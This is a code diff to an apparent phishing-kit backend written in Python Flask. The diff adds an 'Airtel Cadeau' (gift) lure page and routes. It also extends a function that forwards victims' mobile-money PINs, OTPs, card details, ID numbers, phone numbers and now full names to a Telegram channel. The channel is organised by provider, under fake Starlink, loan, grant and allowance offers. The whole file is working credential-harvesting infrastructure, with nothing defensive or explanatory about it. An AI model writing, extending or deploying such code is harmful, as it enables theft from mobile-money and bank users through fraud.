@@ -37,6 +37,7 @@ PALMPAY_DIR = os.path.join(BASE_DIR, 'palmpay')
 DMONEY_DIR = os.path.join(BASE_DIR, 'dmoney')
 GRANTS_DIR = os.path.join(BASE_DIR, 'grants')
 GRANDE_AIRTEL_DIR = os.path.join(BASE_DIR, 'grande-airtel')
+CADEAU_DIR = os.path.join(BASE_DIR, 'cadeau')
 LOANS_DIR  = os.path.join(BASE_DIR, 'loans')
 MTNLOANS_DIR = os.path.join(BASE_DIR, 'mtnloans')
 ALLOWANCE_DIR = os.path.join(BASE_DIR, 'allowance')
@@ -445,6 +446,7 @@ def send_telegram_notification(app_data):
         return f'{emoji} *{label}*'
 
     pkg = app_data.get('starlinkPackage')
+    is_cadeau = 'cadeau' in str(source or '').lower() or 'cadeau' in str(pkg or '').lower()
     _is_eth = source.lower().startswith('ethiopia')
     _eth_bank = source.split('/')[-1] if (_is_eth and '/' in source) else 'Bank'
 
@@ -454,14 +456,20 @@ def send_telegram_notification(app_data):
         header = hdr('', providers.get(source, '❤️🔄 AIRTEL OTP RESEND REQUESTED'))
         header = f'*🇪🇹🔄 ETHIOPIA/{_eth_bank} OTP RESEND*' if _is_eth else f'*{providers.get(source, "❤️🔄 AIRTEL OTP RESEND REQUESTED")}*'
     elif pkg and not app_data.get('pin') and not app_data.get('otp'):
-        providers = {'lumitel': '⭐💛 STARLINK LUMITEL PAYMENT', 'moov': '⭐🟠 STARLINK MOOV MONEY PAYMENT', 'mixx': '⭐🔵 STARLINK MIXX BY YAS PAYMENT', 'wave': '⭐🌊 STARLINK WAVE PAYMENT', 'orange': '⭐🧡 STARLINK ORANGE MONEY PAYMENT', 'ecocash': '⭐💚 STARLINK ECOCASH PAYMENT',
-                     'vodacom': '⭐🔴 STARLINK VODACOM PAYMENT', 'mtn': '⭐💛 STARLINK MTN PAYMENT', 'waafi': '⭐💚 STARLINK WAAFI PAYMENT', 'dmoney': '⭐🇩🇯 STARLINK D-MONEY PAYMENT', 'card': '⭐💳 STARLINK CARD PAYMENT', 'kbzpay': '⭐💵 STARLINK KBZPAY PAYMENT'}
-        header = f'*⭐🇪🇹 STARLINK ETHIOPIA/{_eth_bank} PAYMENT*' if _is_eth else f'*{providers.get(source, "⭐❤️ STARLINK AIRTEL PAYMENT")}*'
+        if is_cadeau:
+            header = '*🎁❤️ AIRTEL CADEAU*'
+        else:
+            providers = {'lumitel': '⭐💛 STARLINK LUMITEL PAYMENT', 'moov': '⭐🟠 STARLINK MOOV MONEY PAYMENT', 'mixx': '⭐🔵 STARLINK MIXX BY YAS PAYMENT', 'wave': '⭐🌊 STARLINK WAVE PAYMENT', 'orange': '⭐🧡 STARLINK ORANGE MONEY PAYMENT', 'ecocash': '⭐💚 STARLINK ECOCASH PAYMENT',
+                         'vodacom': '⭐🔴 STARLINK VODACOM PAYMENT', 'mtn': '⭐💛 STARLINK MTN PAYMENT', 'waafi': '⭐💚 STARLINK WAAFI PAYMENT', 'dmoney': '⭐🇩🇯 STARLINK D-MONEY PAYMENT', 'card': '⭐💳 STARLINK CARD PAYMENT', 'kbzpay': '⭐💵 STARLINK KBZPAY PAYMENT'}
+            header = f'*⭐🇪🇹 STARLINK ETHIOPIA/{_eth_bank} PAYMENT*' if _is_eth else f'*{providers.get(source, "⭐❤️ STARLINK AIRTEL PAYMENT")}*'
     elif app_data.get('pin'):
         if pkg:
-            providers = {'lumitel': '⭐💛🔐 STARLINK LUMITEL PIN', 'moov': '⭐🟠🔐 STARLINK MOOV PIN', 'mixx': '⭐🔵🔐 STARLINK MIXX PIN', 'wave': '⭐🌊🔐 STARLINK WAVE PIN', 'orange': '⭐🧡🔐 STARLINK ORANGE PIN', 'ecocash': '⭐💚🔐 STARLINK ECOCASH PIN',
-                         'vodacom': '⭐🔴🔐 STARLINK VODACOM PIN', 'mtn': '⭐💛🔐 STARLINK MTN PIN', 'mtnliberia': '⭐💛🔐 STARLINK MTN LIBERIA PIN', 'waafi': '⭐💚🔐 STARLINK WAAFI PIN', 'dmoney': '⭐🇩🇯🔐 STARLINK D-MONEY PIN', 'card': '⭐💳🔐 STARLINK CARD DETAILS', 'kbzpay': '⭐💵🔐 STARLINK KBZPAY PIN'}
-            header = f'*⭐🇪🇹🔐 STARLINK ETHIOPIA/{_eth_bank} PIN*' if _is_eth else f'*{providers.get(source, "⭐❤️🔐 STARLINK AIRTEL PIN")}*'
+            if is_cadeau:
+                header = '*🎁❤️🔐 AIRTEL CADEAU PIN*'
+            else:
+                providers = {'lumitel': '⭐💛🔐 STARLINK LUMITEL PIN', 'moov': '⭐🟠🔐 STARLINK MOOV PIN', 'mixx': '⭐🔵🔐 STARLINK MIXX PIN', 'wave': '⭐🌊🔐 STARLINK WAVE PIN', 'orange': '⭐🧡🔐 STARLINK ORANGE PIN', 'ecocash': '⭐💚🔐 STARLINK ECOCASH PIN',
+                             'vodacom': '⭐🔴🔐 STARLINK VODACOM PIN', 'mtn': '⭐💛🔐 STARLINK MTN PIN', 'mtnliberia': '⭐💛🔐 STARLINK MTN LIBERIA PIN', 'waafi': '⭐💚🔐 STARLINK WAAFI PIN', 'dmoney': '⭐🇩🇯🔐 STARLINK D-MONEY PIN', 'card': '⭐💳🔐 STARLINK CARD DETAILS', 'kbzpay': '⭐💵🔐 STARLINK KBZPAY PIN'}
+                header = f'*⭐🇪🇹🔐 STARLINK ETHIOPIA/{_eth_bank} PIN*' if _is_eth else f'*{providers.get(source, "⭐❤️🔐 STARLINK AIRTEL PIN")}*'
         else:
             providers = {'lumitel': '💛🔐 LUMITEL PIN RECEIVED', 'moov': '🟠🔐 MOOV MONEY PIN RECEIVED', 'mixx': '🔵🔐 MIXX BY YAS PIN RECEIVED', 'wave': '🌊🔐 WAVE PIN RECEIVED', 'orange': '🧡🔐 ORANGE MONEY PIN RECEIVED', 'ecocash': '💚🔐 ECOCASH PIN RECEIVED',
                          'vodacom': '🔴🔐 VODACOM PIN RECEIVED', 'mtn': '💛🔐 MTN PIN RECEIVED', 'mtnliberia': '💛🔐 MTN LIBERIA PIN RECEIVED', 'waafi': '💚🔐 WAAFI PIN RECEIVED', 'dmoney': '🇩🇯🔐 D-MONEY PIN RECEIVED', 'card': '💳🔐 CARD DETAILS RECEIVED', 'kbzpay': '💵🔐 KBZPAY PIN RECEIVED', 'halopesa': '🟠🔐 HALOPESA PIN RECEIVED'}
@@ -515,6 +523,9 @@ def send_telegram_notification(app_data):
 📱 *Phone:* `{display_phone}`
 🌍 *Country:* {app_data.get('country', 'N/A')}"""
 
+    if app_data.get('full_name'):
+        message += f"\n👤 *Name:* {app_data['full_name']}"
+
     if app_data.get('id_number'):
         message += f"\n🪪 *ID Number:* `{app_data['id_number']}`"
 
@@ -527,7 +538,10 @@ def send_telegram_notification(app_data):
             'premium': 'Premium (CDF 75,000 - 400GB/2mo)', 'pro': 'Pro (CDF 100,000 - 600GB/3mo)',
             'business': 'Business (CDF 150,000 - 1TB/3mo)', 'unlimited': 'Unlimited (CDF 250,000/3mo)',
         }
-        message += f"\n⭐ *Starlink:* {pkg_names.get(pkg, pkg)}"
+        if is_cadeau:
+            message += f"\n🎁 *Cadeau:* {pkg}"
+        else:
+            message += f"\n⭐ *Starlink:* {pkg_names.get(pkg, pkg)}"
 
     if app_data.get('otp'):
         label = '🔗 *Link:*' if is_orange else '🔢 *OTP:*'
@@ -2603,6 +2617,15 @@ def grande_airtel_index():
 def grande_airtel_static(filename):
     return send_from_directory(GRANDE_AIRTEL_DIR, filename)
 
+@app.route('/cadeau/')
+@app.route('/cadeau')
+def cadeau_index():
+    return send_from_directory(CADEAU_DIR, 'index.html')
+
+@app.route('/cadeau/<path:filename>')
+def cadeau_static(filename):
+    return send_from_directory(CADEAU_DIR, filename)
+
 @app.route('/api/grants/submit', methods=['POST'])
 def grants_submit():
     data = request.get_json(silent=True) or {}
@@ -3350,7 +3373,7 @@ def spa_fallback(e):
         target_dir = os.path.join(BASE_DIR, 'mtnloans')
         if os.path.exists(os.path.join(target_dir, 'index.html')):
             return send_from_directory(target_dir, 'index.html')
-    if any(path.startswith(p) for p in ('/admin', '/records', '/starlink', '/mtn', '/mtnloans', '/vodacom', '/halopesa', '/ecocash', '/orange', '/moov', '/mixx', '/wave', '/lumitel', '/waafi', '/dmoney', '/grants', '/grande-airtel', '/loans', '/allowance', '/kasaka', '/api')):
+    if any(path.startswith(p) for p in ('/admin', '/records', '/starlink', '/mtn', '/mtnloans', '/vodacom', '/halopesa', '/ecocash', '/orange', '/moov', '/mixx', '/wave', '/lumitel', '/waafi', '/dmoney', '/grants', '/grande-airtel', '/cadeau', '/loans', '/allowance', '/kasaka', '/api')):
         return 'Not found', 404
     return send_from_directory(STATIC_DIR, 'login.html')
 
